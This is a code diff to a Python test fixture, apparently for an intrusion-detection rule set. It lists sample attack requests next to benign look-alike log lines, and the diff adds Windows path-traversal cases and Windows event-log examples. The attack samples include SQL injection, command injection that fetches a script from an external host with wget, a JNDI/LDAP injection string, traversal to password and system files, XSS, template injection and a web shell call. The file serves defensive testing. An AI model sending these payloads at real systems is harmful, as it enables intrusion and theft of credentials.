@@ -30,7 +30,9 @@ ATTACKS = {
     "web.sqli": ["GET /item.php?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1",
                  "GET /p?id=1' AND SLEEP(5)-- HTTP/1.1"],
     "web.cmd": [f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1", "proc=cmd.exe /c whoami"],
-    "web.traversal": ["GET /download?file=../../../../etc/passwd HTTP/1.1"],
+    "web.traversal": ["GET /download?file=../../../../etc/passwd HTTP/1.1",
+                      "GET /view?file=c:\\windows\\system32\\drivers\\etc\\hosts HTTP/1.1",
+                      "GET /c:/windows/system32/cmd.exe HTTP/1.1"],
     "web.xss": ["GET /search?q=<script>alert(1)</script> HTTP/1.1"],
     "web.injection": [f"ua=\"${{jndi:ldap://{EXT}/a}}\"", "GET /page?name={{7*7}} HTTP/1.1"],
     "web.shell": ["POST /uploads/x.php?cmd=id HTTP/1.1"],
@@ -42,7 +44,10 @@ ATTACKS = {
 BENIGN = ["GET /union-station/select.html HTTP/1.1", f"sshd: Failed password for jdoe from {IP} port 22",
           "user login password=****** ok", "password= empty", "select count(*) from users",
           "GET /img/../logo.png HTTP/1.1", "the script ran at noon", "onboarding=1 step=2",
-          "GET /docs/tar-guide.html HTTP/1.1", "secret=REDACTED"]
+          "GET /docs/tar-guide.html HTTP/1.1", "secret=REDACTED",
+          # a Windows event naming a System32 process is not a request for it (field digest, 2026-12-10)
+          "An account was logged on. ProcessName='C:\\Windows\\System32\\lsass.exe' IpAddress=-",
+          "Process Name:\tC:\\Windows\\System32\\services.exe"]
 
 EVE = json.dumps({"timestamp": "2026-10-21T17:00:00.000000+0000", "event_type": "alert", "src_ip": IP,
                   "src_port": 51515, "dest_ip": DST, "dest_port": 80, "proto": "TCP",
